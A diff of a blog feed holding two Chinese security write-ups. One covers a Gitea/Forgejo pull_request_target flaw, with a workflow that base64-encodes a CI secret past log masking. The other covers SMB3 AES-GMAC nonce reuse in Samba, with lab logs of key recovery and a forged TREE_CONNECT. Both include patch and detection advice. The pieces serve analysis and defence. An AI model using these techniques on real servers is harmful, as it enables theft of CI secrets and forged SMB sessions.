-<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">name:</span> <span class="string">leak</span></span><br><span class="line"><span class="attr">on:</span> <span class="string">pull_request_target</span></span><br><span class="line"><span class="attr">jobs:</span></span><br><span class="line">  <span class="attr">pwn:</span></span><br><span class="line">    <span class="attr">runs-on:</span> <span class="string">ubuntu-latest</span></span><br><span class="line">    <span class="attr">steps:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">run:</span> <span class="string">|</span></span><br><span class="line">          <span class="string">echo</span> <span class="string">&quot;B64=$(printf &#x27;%s&#x27; &#x27;$<span class="template-variable">&#123;&#123; secrets.FLAG &#125;&#125;</span>&#x27; | base64 -w0)&quot;</span></span><br></pre></td></tr></table></figure>
-<p><code>leak2</code>  的 commit 是  <code>8cdbeaa12ba144085a0d63429b268311b7ba9f46</code> 。attacker 先用  <code>leak2</code>  向  <code>main</code>  建普通 PR #3，让 base 仓库生成  <code>refs/pull/3/head</code> ；再建  <code>pr4</code>  分支，向  <code>main-1-g8cdbeaa12ba144085a0d63429b268311b7ba9f46</code>  建 PR #4。PR #4 返回 201，数据库里的 base 和 merge_base 都落在  <code>8cdbeaa...</code>  上， <code>action_run</code>  表里出现第 2 行：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">trigger_event        = pull_request_target</span><br><span class="line">workflow_id          = leak.yml</span><br><span class="line">workflow_commit_sha  = 8cdbeaa12ba144085a0d63429b268311b7ba9f46</span><br><span class="line">ref                  = refs/pull/4/head</span><br><span class="line">is_fork_pull_request = 1</span><br><span class="line">need_approval        = 0</span><br><span class="line">status               = 1 (success)</span><br></pre></td></tr></table></figure>
-<p>runner 日志里，明文  <code>secrets.FLAG</code>  被自动打码成  <code>***</code> ，但 base64 后的字符串没有被拦：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">B64=RkxBR19zZWNyZXRfM2hhb19naXRlYV8yMDI2MTIyNQ==</span><br><span class="line"># 解码 = FLAG_secret_3hao_gitea_20261225</span><br></pre></td></tr></table></figure>
-<div class="note warning">
-<p>这里的  <code>FLAG</code>  是靶场自己配置的测试 secret，不是任何真实凭据。输出 base64 只是为了绕开 runner 日志对明文 secret 的自动打码，方便证明拿到的是完整值。</p>
-</div>
-<p>同样的 describe base 请求在 29.0.0-dev 上（第一轮的 PR #2）仍然返回 201， <code>base_branch</code>  也仍然原样存成 describe 串，但  <code>action_run</code>  表是 0 行。原因是 #40440（ <code>e1d2e94a</code> ，2026-11-21）把  <code>pull_request_target</code>  改成从 default branch 读 workflow， <code>services/actions/notifier_helper.go:265-273</code>  里多了一段  <code>defaultCommit</code>  判断。注意：29-dev 的 PR 创建校验仍然没有 Forgejo 那种  <code>ErrBaseIsNotBranch</code> ，它只是把 secrets 链在 workflow 读取处截断了。</p>
-<h3 id="为什么-29-dev-的缓解不算完整修复"><a class="anchor" href="#为什么-29-dev-的缓解不算完整修复">#</a> 为什么 29-dev 的缓解不算完整修复</h3>
-<p>#40440 只是把  <code>pull_request_target</code>  的 workflow 来源固定到 default branch，确实切断了 “从攻击者 commit 读 workflow” 这条最危险的路径；但它没有回答 “PR 的 base 为什么可以不是分支”。在我们的 29-dev 实例里，PR #2 仍然能建出来，数据库里仍然存着  <code>main-1-g...</code>  的 base，说明入口校验还是缺的。对只跑  <code>pull_request</code> （非 target）的仓库，或者未来某个新的触发器又从 base 取 commit，这个口子仍可能被重新利用。更稳妥的做法还是把 Forgejo 补丁里的  <code>ErrBaseIsNotBranch</code>  和  <code>show-ref --verify</code>  一起 backport 过来，而不是只靠 default branch 这一层。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798149539053-d2a24-gitea_28_code_path.png?v=1" alt="Gitea 28.5.0 入口与执行链" /></p>
-<h2 id="四-版本矩阵与-gogs"><a class="anchor" href="#四-版本矩阵与-gogs">#</a> 四、版本矩阵与 Gogs</h2>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798149633194-4mn7k-gitea_version_matrix.png?v=1" alt="Gitea / Gitea dev / Gogs 版本矩阵" /></p>
-<p>Gogs 这边没有 Actions 模块，也不存在  <code>pull_request_target</code> ；它的  <code>HasBranch</code> / <code>RepoHasBranch</code>  走  <code>git show-ref --verify --end-of-options refs/heads/&lt;name&gt;</code> ，精确匹配 ref，不解析 revision 表达式；建 PR 前  <code>comparePull</code>  先  <code>if !baseGitRepo.HasBranch(ctx, base) return 404</code> 。所以 Gogs 0.14.4 和 main 都不在这条链上。</p>
-<h2 id="五-公网暴露面79-台可达-forgejo-里-671-仍在受影响版本"><a class="anchor" href="#五-公网暴露面79-台可达-forgejo-里-671-仍在受影响版本">#</a> 五、公网暴露面：79 台可达 Forgejo 里 67.1% 仍在受影响版本</h2>
-<p>写稿时我们顺手做了一轮只读测绘：把公开的实例列表和搜索引擎里的 “Powered by Forgejo” / “Gitea: Git with a cup of coffee” 命中并起来，去重得到 149 个域名；每个域名只打三个只读 GET—— <code>/api/v1/version</code> 、 <code>/user/sign_up</code> 、 <code>/api/v1/repos/search?limit=30</code> ——84 台有响应（Forgejo 79，Gitea 5）。没登录、没提交任何表单、没碰业务数据。</p>
-<p><strong>版本分布（79 台 Forgejo）</strong></p>
-<ul>
-<li>受影响（15.0.x &lt; 15.0.15、16.x、17.0.0–17.0.4）：53 台，67.1%</li>
-<li>已修（17.0.5 ×20、15.0.15 ×1）：21 台，26.6%</li>
-<li>11.x 老版 2 台；dev 版 3 台</li>
-</ul>
-<p>单看版本号，17.0.5 有 20 台、17.0.4 还有 16 台 —— 补丁发了两天，停在 17.0.4 的比升上 17.0.5 的少不了几台。</p>
-<p><strong>配置特征</strong></p>
-<ul>
-<li>Actions 在用：79 台里 58 台（73.4%）；53 台受影响实例里 39 台（73.6%）</li>
-<li>开放注册：79 台里 9 台（11.4%）的  <code>/user/sign_up</code>  直接给邮箱注册表单；50 台明确关闭；20 台被 Anubis / Cloudflare 挡住看不出</li>
-<li>三样凑齐（受影响 + Actions 在用 + 开放注册）：5 台 —— 版本分别是 17.0.3、15.0.14、15.0.11、17.0.2、15.0.14</li>
-<li>另有 8 台是「受影响 + Actions 在用 + 注册状态被 Anubis/CF 挡住」；26 台是「受影响 + Actions 在用 + 注册关闭」</li>
-</ul>
-<p><strong>Gitea 那 5 台</strong>：28.3.0 一台（按本文前面的同源分析在射程内）、29.0.0-dev 一台（已缓解）、1.27.3 两台、1.15.9 一台。</p>
-<p>口径说明： <code>has_actions</code>  取的是  <code>/api/v1/repos/search</code>  最近 30 个公开仓库的仓库字段，是抽样，不是实例级开关；「开放注册」只看  <code>/user/sign_up</code>  给不给带  <code>name=&quot;email&quot;</code>  的注册表单，没区分「注册需管理员批准」。全程只读三个 GET，没登录、没提交任何表单、没碰业务数据。</p>
-<p>三样凑齐的 5 台未列名单，避免指路。</p>
-<h2 id="六-修复面与检测"><a class="anchor" href="#六-修复面与检测">#</a> 六、修复面与检测</h2>
-<p>截至 2026-12-25，Gitea 官方没有发布对应 advisory；公开的 NVD/GHSA/Corgea/ostorlab/rescana 分析也都只写了 Forgejo。我们把代码和本机实测整理在这里：28.5.0 接上  <code>act_runner</code>  后， <code>pull_request_target</code>  以  <code>need_approval=0</code>  实跑，secret 被编成 base64 从 runner 日志带出。建议 Gitea 28.5.0 用户先按临时缓解处理：关闭 Actions，或至少禁止 fork PR 触发  <code>pull_request_target</code> ；等 Gitea 把 #40440 和 PR 创建校验一起 backport 到稳定版再恢复。</p>
-<p>如果要在自己的实例里排查，可以先从 PR 的 base 名称入手：</p>
-<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="comment">-- Gitea 28.5.0 SQLite</span></span><br><span class="line"><span class="keyword">SELECT</span> <span class="keyword">id</span>, base_branch, head_branch</span><br><span class="line"><span class="keyword">FROM</span> pull_request</span><br><span class="line"><span class="keyword">WHERE</span> base_branch GLOB <span class="string">&#x27;*-g[0-9a-f]*&#x27;</span>;</span><br></pre></td></tr></table></figure>
-<p>再关联  <code>action_run</code> ，看  <code>trigger_event='pull_request_target'</code>  且  <code>workflow_commit_sha</code>  不等于 base 仓库默认分支 head 的记录：</p>
-<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="keyword">id</span>, trigger_event, workflow_id, workflow_commit_sha,</span><br><span class="line">       is_fork_pull_request, need_approval</span><br><span class="line"><span class="keyword">FROM</span> action_run</span><br><span class="line"><span class="keyword">WHERE</span> trigger_event = <span class="string">&#x27;pull_request_target&#x27;</span></span><br><span class="line">  <span class="keyword">AND</span> workflow_commit_sha <span class="keyword">NOT</span> <span class="keyword">IN</span> (</span><br><span class="line">    <span class="keyword">SELECT</span> commit_id <span class="keyword">FROM</span> branch</span><br><span class="line">    <span class="keyword">WHERE</span> <span class="keyword">name</span> = <span class="string">&#x27;main&#x27;</span> <span class="keyword">AND</span> repo_id = action_run.repo_id</span><br><span class="line">  );</span><br></pre></td></tr></table></figure>
-<p>对写检测规则的人来说，这里还有一个容易漏掉的点：不要只匹配标准的  <code>git describe</code>  输出格式。describe 串里的 tag 段可以是任意字符串，真正起作用的是末尾的  <code>-g&lt;hex&gt;</code> ；只按  <code>v1.0-1-g...</code>  这种模板去匹配，会漏掉  <code>main-1-g...</code> 、 <code>foo-1-g...</code>  这类同样能被 git 解析的变体。更稳的检测是直接看 PR 的 base 是否等于仓库里真实存在的分支名，而不是做字符串正则。</p>
-<p>最后放一张本机靶场的证据图：</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798151154263-rmjyq-gitea_lab_evidence.png?v=1" alt="Gitea 28.5.0 本机靶场证据" /></p>
-<h2 id="七-结论"><a class="anchor" href="#七-结论">#</a> 七、结论</h2>
-<ul>
-<li>Gitea 28.5.0（当前 stable）和 Forgejo 15.0.14 共享同一条 base ref →  <code>GetCommit</code>  →  <code>DetectWorkflows</code>  链， <code>IsBranchExist</code>  的  <code>cat-file</code>  判断会被 describe 形态的 revision 表达式骗过。</li>
-<li>本机 28.5.0 实测：describe base 的 PR #4 返回 201， <code>merge_base</code>  指向 PR #3 的 head commit； <code>action_run</code>  #2 以  <code>need_approval=0</code>  实跑成功，runner 日志里的 base64 解码得到靶场  <code>FLAG</code> 。29.0.0-dev 由 #40440 改成 default branch 读取后  <code>action_run=0</code> ，但 PR 创建校验仍缺。</li>
-<li>Gogs 无 Actions、分支校验用  <code>show-ref --verify</code> ，不受影响。</li>
-<li>Gitea 官方尚未发 advisory；建议先关闭 Actions 或限制 fork PR 的 target 事件，等稳定版修复。</li>
-</ul>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞分析</tag>
-        <tag>CVE-2026-159194</tag>
-        <tag>Forgejo</tag>
-        <tag>Git</tag>
-        <tag>Gitea</tag>
       </tags>
   </entry>
   <entry>
@@ -3427,102 +3427,6 @@
       </tags>
   </entry>
   <entry>
-    <title>SMB3 AES-128-GMAC 签名 nonce 重用：从 Samba 4.23.14 的删算法补丁到一条伪造的 TREE_CONNECT</title>
-    <url>/2026/12/25/smb3-aes128-gmac-nonce-reuse-cve-2026-126983/</url>
-    <content><![CDATA[<h2 id="先说结论"><a class="anchor" href="#先说结论">#</a> 先说结论</h2>
-<p>SMB 3.1.1 的 AES-128-GMAC 签名把 nonce 直接钉在 MessageId 上： <code>nonce = LE64(MessageId) || LE32(flags &amp; 1)</code> 。MessageId 只在一条连接内唯一，而会话的签名密钥是跨连接共用的。一个会话绑到第二条连接时，新连接的 MessageId 从 1 重新数，绑定用的 SESSION_SETUP 又照旧用会话密钥签名 —— 同一把密钥、同一个 nonce，签了两条不同的消息。GMAC 的安全前提（同一把 key 下 nonce 绝不重复）就这么被打破了。</p>
-<p>在 Samba 4.23.13 上把整条链路搭了一遍：三次 multichannel bind 拿到三条 nonce 相同、内容不同的响应，解出 GHASH 子密钥 H；再从一条见过的 mid=7 请求签名里取出 E_K (J0₇)，在另一条通道上用 mid=7 发出一条伪造的 TREE_CONNECT，服务器回了 STATUS_SUCCESS。另外还测到一条不依赖 multichannel 的路：Samba 会给「指向别人会话的 SESSION_SETUP」的错误响应签名，MessageId 由攻击者定，所以把 multichannel 关掉照样能凑出同 nonce 的多个签名。</p>
-<a id="more"></a>
-<h2 id="nonce-里只有-messageid"><a class="anchor" href="#nonce-里只有-messageid">#</a> nonce 里只有 MessageId</h2>
-<p>SMB 3.1.1 把签名算法也做成了可协商项：NEGOTIATE 里带一个 0x0008（SMB2_SIGNING_CAPABILITIES）上下文，双方在三种算法里挑一种：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">0x0000  HMAC-SHA256     （&lt;= 3.0.2 的默认）</span><br><span class="line">0x0001  AES-128-CMAC    （&gt;= 3.0.2 的默认）</span><br><span class="line">0x0002  AES-128-GMAC    （只有 3.1.1 有）</span><br></pre></td></tr></table></figure>
-<p>Samba 从 4.15.0 起支持 AES-128-GMAC，并且在  <code>server smb3 signing algorithms</code>  和  <code>client smb3 signing algorithms</code>  的默认值里把它排在第一 —— 两台默认配置的 Samba 3.1.1 连起来，协商出来的就是 GMAC。</p>
-<p>GMAC 就是 AES-GCM 只做认证的那一半：把 Signature 字段清零后的整条 PDU 当 AAD，输出 16 字节 tag。它的 12 字节 nonce 是这么拼的：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">nonce = LE64(MessageId) || LE32(flags &amp; 1)      // bit0: 服务器→客户端；bit1: SMB2 CANCEL</span><br></pre></td></tr></table></figure>
-<p>这是 MS-SMB2 写死的规定。GCM/GMAC 要求同一把 key 下 nonce 绝不重复；重复一次，两个 tag 相减就能把 GHASH 的乘法子密钥 H 解出来，之后任意伪造。</p>
-<p>在一条连接里 MessageId 递增，看起来没问题。问题出在「一条连接」这个边界：session 的签名密钥是 session 级的，MessageId 是 connection 级的。</p>
-<h2 id="两条路"><a class="anchor" href="#两条路">#</a> 两条路</h2>
-<h3 id="路-amultichannel-的-session-bind"><a class="anchor" href="#路-amultichannel-的-session-bind">#</a> 路 A：multichannel 的 session bind</h3>
-<p>SMB Multichannel 允许把同一个会话绑到多条连接上。MS-SMB2 3.3.5.2.4 规定：新连接发来的、带 SMB2_SESSION_FLAG_BINDING（0x0002）的 SESSION_SETUP，服务器要用<strong>这个会话的 Session.SigningKey</strong> 去验签；这个请求和它的 MPR 响应也都是用会话密钥签的。</p>
-<p>于是每次 bind：新连接的 MessageId 从 1 开始，签名密钥还是那把 K。两次 bind 就在 mid=1 上撞出同一个 nonce。中间人不需要持有任何密钥 —— 会话 ID 和 ClientGuid 都在明文头里，开新连接发 bind 就能让服务器用会话密钥签出响应。攻击者还可以主动把客户端的副通道打断，逼客户端重连、重新 bind。</p>
-<h3 id="路-bsession_setup-的错误响应-oracle"><a class="anchor" href="#路-bsession_setup-的错误响应-oracle">#</a> 路 B：SESSION_SETUP 的错误响应 oracle</h3>
-<p>Samba 的调度层里 SESSION_SETUP 是个特例：做签名校验的时候，这条请求还没绑定到 session 对象上，于是它被排除在通用验签之外。结果就是 —— 随便开一条新连接，发一条 SESSION_SETUP，把 header 里的 SessionId 填成受害会话，签名随便填 16 字节。服务器查到了这个 session，于是<strong>用受害会话的签名密钥</strong>给这条错误响应签名，而且 MessageId 是攻击者自己选的。</p>
-<p>这一条不需要 multichannel。三种请求形状能拿到三种不同的 status，于是同一个 MessageId 下就有三条内容不同的消息、三个不同的 tag：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">plain   status=0xc0000203   （普通 SESSION_SETUP，带一个 SPNEGO blob）</span><br><span class="line">bind    status=0xc00000d0   （带 BINDING flag）</span><br><span class="line">noblob  status=0xc000000d   （SecurityBufferOffset/Length 都不给）</span><br></pre></td></tr></table></figure>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798231810200-gdqkv-gmac-fig1.png?v=2" alt="两条 nonce 重用路径与 GHASH 密钥恢复流程" /></p>
-<h2 id="靶场实测samba-42313"><a class="anchor" href="#靶场实测samba-42313">#</a> 靶场实测（Samba 4.23.13）</h2>
-<p>环境：自己编译的 Samba 4.23.13， <code>server min protocol = SMB3_11</code> 、 <code>server multi channel support = yes</code> 、 <code>server smb3 signing algorithms = AES-128-GMAC AES-128-CMAC</code> ；客户端用 impacket 的 NTLM 拼原始 SMB2 报文，签名自己算。</p>
-<h3 id="1-三次-bind同一个-nonce三个-tag"><a class="anchor" href="#1-三次-bind同一个-nonce三个-tag">#</a> 1. 三次 bind：同一个 nonce，三个 tag</h3>
-<p>会话在连接 A 上正常建好（ss1 → 0xc0000016，ss2 → 0x0）。然后开三条新连接 B/C/D，ClientGuid 相同，第一条消息就是带 BINDING 标志的 SESSION_SETUP，MessageId=1：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">[A] dialect=0x311 sign_algo=AES-128-GMAC cipher=None ctx=[(1, 38), (8, 4)]</span><br><span class="line">[A] ss1 status=0xc0000016 session_id=0x9af4e543</span><br><span class="line">[A] ss2 status=0x0 session_id=0x9af4e543</span><br><span class="line">[A] signing key = 65f4e508…03dff3</span><br><span class="line">[A] echo status=0x0 sig_ok=True</span><br><span class="line">[B] bind resp status=0xc0000016 mid=1 flags=0x9 sig_ok=True nonce=010000000000000001000000 tag=f1697daeb4f0252c8f5fc1fb560121b1</span><br><span class="line">[C] bind resp status=0xc0000016 mid=1 flags=0x9 sig_ok=True nonce=010000000000000001000000 tag=7ffdec63321e0d1cca22eacedcff33b4</span><br><span class="line">[D] bind resp status=0xc0000016 mid=1 flags=0x9 sig_ok=True nonce=010000000000000001000000 tag=5ad7d844f9b3755e3991cf17a945cf9b</span><br></pre></td></tr></table></figure>
-<p>nonce 那 12 个字节  <code>010000000000000001000000</code>  就是 LE64 (1) 加 LE32 (1)：MessageId=1，flags bit0=1（响应方向）。三条消息的 NTLM challenge 各不相同，tag 自然不同。</p>
-<h3 id="2-解-ghash-子密钥-h"><a class="anchor" href="#2-解-ghash-子密钥-h">#</a> 2. 解 GHASH 子密钥 H</h3>
-<p>两条消息 z₁、z₂ 的 tag 相减，未知量 E_K (J0) 被消掉，剩下一个关于 H 的 GF (2¹²⁸) 多项式：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">t₁ ⊕ t₂ = GHASH_H(z₁) ⊕ GHASH_H(z₂)</span><br></pre></td></tr></table></figure>
-<p>13 次的多项式求根，再用第三条 bind 响应过滤：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">[gf2_128] polynomial degree 13 -&gt; 1 roots</span><br><span class="line">root candidates: 1</span><br><span class="line">after 3rd-pair filter: 1 candidate(s): [&#x27;a2ce4f439dcada54fa1dca159cc1c636&#x27;]</span><br><span class="line">recovered H = a2ce4f439dcada54fa1dca159cc1c636  matches true H: True</span><br></pre></td></tr></table></figure>
-<p><code>matches true H</code>  是实验里拿会话密钥算 AES_K (0) 对照的（攻击者没有 K，这一行只是为了确认数学没错）。多跑几次，候选根的个数在 1~4 之间浮动，拿第三个 bind 响应一对，总能收敛到 1 个。</p>
-<h3 id="3-取-e_kj07伪造-tree_connect"><a class="anchor" href="#3-取-e_kj07伪造-tree_connect">#</a> 3. 取 E_K (J0₇)，伪造 TREE_CONNECT</h3>
-<p>H 到手以后，从通道 B 上一条合法的 mid=7 请求签名（TREE_CONNECT，中间人看得到它的 tag）就能反出这条 nonce 的掩码：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">E_K(J0_7) = t7 ⊕ GHASH_H(z7)</span><br></pre></td></tr></table></figure>
-<p>于是通道 C 上 mid=7 还没用过的位置，可以塞任意内容：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">E_K(J0_7) = bf7e7385823d331df30323e7bb90fa66</span><br><span class="line">forged TREE_CONNECT mid=7 tag=94011d909c3eedf812318efabff1cfbb</span><br><span class="line">[C] forged TREE_CONNECT status=0x0 tree_id=0xa8bd655</span><br></pre></td></tr></table></figure>
-<p>服务器验签通过，返回 STATUS_SUCCESS 并建了树连接。全程没碰过会话密钥。</p>
-<h3 id="4-关掉-multichanneloracle-还在"><a class="anchor" href="#4-关掉-multichanneloracle-还在">#</a> 4. 关掉 multichannel，oracle 还在</h3>
-<p>把  <code>server multi channel support = no</code>  之后，bind 那条路被堵死（带 BINDING 的请求回 0xc00000d0）。但路 B 还活着 —— 换三种请求形状、同一个 MessageId=7：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">negotiated sign_algo=AES-128-GMAC  victim sid=0x100b319e</span><br><span class="line">plain   status=0xc0000203 len=73 signed_ok=True tag=695efaea66d3aa0f8c8a602fba1ff757</span><br><span class="line">bind    status=0xc00000d0 len=73 signed_ok=True tag=0179adad2eea142c5cf290c785dd78da</span><br><span class="line">noblob  status=0xc000000d len=73 signed_ok=True tag=e82001e14f3f233a239d12d631511d9f</span><br><span class="line">[gf2_128] polynomial degree 6 -&gt; 3 roots</span><br><span class="line">roots=3  filtered=3</span><br><span class="line">H_true in candidates: True</span><br><span class="line">candidate 0 -&gt; forged response verifies: False</span><br><span class="line">candidate 1 -&gt; forged response verifies: False</span><br><span class="line">candidate 2 -&gt; forged response verifies: True</span><br><span class="line">accepted candidate matches true H: True</span><br></pre></td></tr></table></figure>
-<p>三条 73 字节的响应只差 4 字节 status，差分多项式同构，过滤不掉 ——3 个候选根里只有一个是真 H，攻击者只能逐个拿伪造响应去试（这里用真实密钥验签代替客户端反应）。试中一个就够。</p>
-<h3 id="5-aes-128-cmac-对照"><a class="anchor" href="#5-aes-128-cmac-对照">#</a> 5. AES-128-CMAC 对照</h3>
-<p>同一个 oracle，把服务器配成  <code>server smb3 signing algorithms = AES-128-CMAC</code>  再跑一遍：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">negotiated sign_algo=AES-128-CMAC (1 = AES-128-CMAC)</span><br><span class="line">ss2 status=0x0  cmac_verify=True</span><br><span class="line">oracle mid=7 status=0xc0000203 flags=0x9 signed=True cmac_verify=True tag=34cbfbe178a4ec268d852ba01d2286a4</span><br><span class="line">second oracle mid=7 tag=34cbfbe178a4ec268d852ba01d2286a4 identical=True</span><br></pre></td></tr></table></figure>
-<p>oracle 一模一样地存在（服务器照样用受害会话的密钥给错误响应签名），但 CMAC 是纯 PRF，没有 nonce：同样的消息两次签出来是同一个 tag（ <code>identical=True</code> ）。拿不到任何能解的东西。这就是为什么这个洞是 GMAC 专属的。</p>
-<h2 id="补丁逆推42313-42314"><a class="anchor" href="#补丁逆推42313-42314">#</a> 补丁逆推：4.23.13 → 4.23.14</h2>
-<p>Samba 安全公告（CVE-2026-126983，12 月 23 日）说得很直白：bind 的 nonce 重用是协议规格本身的问题，改不了，所以把 AES-128-GMAC 从客户端和服务器里整个删掉。4.23.13 → 4.23.14 这批补丁里有 14 条挂在这个 CVE 上，几条关键的：</p>
-<ul>
-<li><strong>patch 24</strong> —— 不再 offer GMAC。提交信息原话：&quot;This can't be fixed without changing the protocol, so remove AES-128-GMAC from the list of known signing algorithms and from the defaults&quot;。旧配置里还写着 GMAC 的，忽略并告警。</li>
-<li><strong>patch 25</strong> —— 删实现。smb2_signing.c 里 87 行签名代码、smb2_signing_key_create () 的 GMAC 分支、smbstatus 的输出，一并去掉。</li>
-<li><strong>patch 23</strong> —— 一个必须一起修的枚举 bug。smb311_capabilities_parse () 里判断未知枚举值用的是 INT32_MAX，可 parse_enum_val () 返回的是 INT32_MIN。不修的话，删掉 GMAC 之后旧配置里那句  <code>AES-128-GMAC</code>  会被截成 0x0000，也就是静默变成 HMAC-SHA256。补丁之后，未知值真的被忽略。</li>
-<li><strong>patch 26</strong> —— 三处「&gt;= SMB2_SIGNING_AES128_GMAC」的规则改成「&gt; SMB2_SIGNING_AES128_CMAC」（bind 换算法只允许 legacy 算法、Cancel 的 mid=0 只对 legacy 开放、带 ASYNC_ID 的 Cancel 用请求的 mid）。原来拿 GMAC 当分界线，GMAC 没了就得换基线。</li>
-<li><strong>patch 27</strong> —— 0x0002 改名 SMB2_SIGNING_AES128_GMAC_BROKEN，编号保留不复用；将来修好的版本要拿新的算法 id。</li>
-<li><strong>patch 30~32</strong> —— testparm /samba-tool testparm 对配置里的 GMAC 告警。</li>
-<li><strong>patch 33</strong> —— WHATSNEW 写明原因和迁移提示。</li>
-</ul>
-<p>升级时有个坑：如果配置里只写了  <code>server smb3 signing algorithms = AES-128-GMAC</code> ，升级后列表变空，SMB2/3 直接连不上。要么把这行删掉用默认值，要么写  <code>-AES-128-GMAC</code> （大写）。旧版本上的缓解写法也是这句：</p>
-<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="section">[global]</span></span><br><span class="line">server smb3 signing algorithms = -AES-128-GMAC</span><br><span class="line">client smb3 signing algorithms = -AES-128-GMAC</span><br></pre></td></tr></table></figure>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798231814094-wirh2-gmac-fig2.png?v=2" alt="Samba 4.23.14 补丁与 ksmbd v3 六连补丁对照" /></p>
-<h2 id="ksmbdv2-四连-v3-六连"><a class="anchor" href="#ksmbdv2-四连-v3-六连">#</a> ksmbd：v2 四连 → v3 六连</h2>
-<p>同一时间，ksmbd 正打算加 AES-GMAC 支持（前面那版补丁 2/2 就把 GMAC 实现了）。Ian Bridges 指出 multichannel bind 分支只检查了 SMB2_FLAGS_SIGNED 标志、根本没验签，于是这组补丁变成了「先修好签名顺序，再谈加 GMAC」。v2 是 4 条，评审后又补了 2 条，v3 六连：</p>
-<ol>
-<li><strong>1/6</strong> —— multichannel bind 请求用 Session.SigningKey 验签（MS-SMB2 3.3.5.2.4）。原来  <code>__process_request()</code>  的通用验签对 SESSION_SETUP 豁免（那时 work-&gt;sess 还没设），请求就一路走到认证，响应还用会话密钥签了。同时补了一个取反漏写的 bug：multichannel 关掉时，SMB3 的 bind 请求会掉进 reauth 分支。</li>
-<li><strong>2/6</strong> —— 按协商出来的算法签，不再永远 CMAC（decode_sign_cap_ctxt 存的算法在 init_smb3_11_server 里被 CMAC 覆盖了）；同一会话的不同连接可能用不同算法，签名密钥要跟自己那把算法绑定。</li>
-<li><strong>3/6</strong> —— 重认证（reauth）也验签；已经绑定的通道上用 channel key，不再一律用 session key。原来一条伪造签名的 reauth 也能换到会话密钥签出来的响应。</li>
-<li><strong>4/6</strong> —— 签 STATUS_NETWORK_SESSION_EXPIRED 之前，先验 MessageId 和请求签名。原先是先签后验，同样是签名 oracle。</li>
-<li><strong>5/6</strong> —— compound 请求按每条命令自己的 header 判签，不再只看第一条的 Flags。</li>
-<li><strong>6/6</strong> —— 未知 / 无效 / 过期会话的请求也要消耗 MessageId，错误路径原来跳过了这一步。</li>
-</ol>
-<h2 id="为什么-messageid-归零不等于-key-换新"><a class="anchor" href="#为什么-messageid-归零不等于-key-换新">#</a> 为什么 MessageId 归零不等于 key 换新</h2>
-<p>这是最容易想歪的一点：看到「新连接 MessageId 从 1 重新开始」，第一反应是「那它的密钥应该也是新的吧」。</p>
-<p>不是。SMB 3.1.1 的 session 签名密钥是建会话时从 SessionKey 用 KDF 一次性派生出来的（label &quot;SMBSigningKey&quot;，喂进 preauth integrity hash），之后这个 session 的所有连接共用它。bind 的 SESSION_SETUP 明确要求用 Session.SigningKey 验签 —— 它没有、也不会因为换了连接就重新派生一把密钥。每条连接只是各自维护一套 MessageId 计数器（这是 MS-SMB2 的设计，用来去重和匹配请求），它跟密钥的生命周期不是一个层级。</p>
-<p>所以准确的说法是：<strong>MessageId 是连接级的，签名密钥是会话级的</strong>；GMAC 的 nonce 只由前者决定，于是「换个连接」这个动作就把 nonce 空间重放了一遍。ksmbd 的 2/6 里有句话说的就是这个 ——session signing key 属于建立会话的那条连接，channel key 才是每条通道自己的；而绑定交换用的是前者。</p>
-<h2 id="和-aes-cmac-的对照以及-windows-三项缓解的盲区"><a class="anchor" href="#和-aes-cmac-的对照以及-windows-三项缓解的盲区">#</a> 和 AES-CMAC 的对照，以及 Windows 三项缓解的盲区</h2>
-<p>CMAC 的对照上面已经给了：oracle 还在，签出来的东西是确定的（同消息同 tag），没有 nonce 可重用，解不出任何东西。这个洞的全部密码学来源就是「nonce 撞了」四个字。</p>
-<p>Windows 这边，微软 12 月 23 日发了 ADV260003（CVSS 7.4，Spoofing），说补丁还在做，先给了三个缓解选项。对着实测结果，每个都有覆盖不到的地方：</p>
-<p><strong>选项 3：关掉 SMB Multichannel。</strong> 微软的说法是「eliminates the session-binding nonce reuse path」—— 它只承诺堵 bind 那条路。在 Samba 4.23.13 上实测：multichannel=no 时，路 B 的 oracle 照样工作（三条同 nonce 不同消息 → 3 个候选根 → 逐个试出一个 → 伪造响应验签通过）。所以「关了 multichannel 就安全」对未打补丁的 Samba 是错误的安全感；对 Windows 来说，只要它也有「给别人的会话的错误响应签名」这种行为，这个盲区就一样存在 —— 微软的公告没有提这一条，Samba 的公告专门写了「doesn't even need multichannel」。</p>
-<p><strong>选项 2：把 AES-GMAC 从签名算法顺序里拿掉。</strong> 这是本端策略（SigningAlgorithmOrder，客户端和服务端各配各的，重启后生效）。它不改 oracle 本身 ——CMAC 下那个签名 oracle 依然在，只是没 nonce；也不约束同一张网里的其它 SMB 实现（Samba、ksmbd、NAS 固件）。还有个 Samba 侧的坑：升级后旧配置里写死的 GMAC 会变成空列表直接连不上（见 patch 30~32 的告警）。另外 SMB over RDMA 的机器不能用这个选项 —— 微软说 RDMA 下换非 GMAC 算法会触发 0x27 bugcheck。</p>
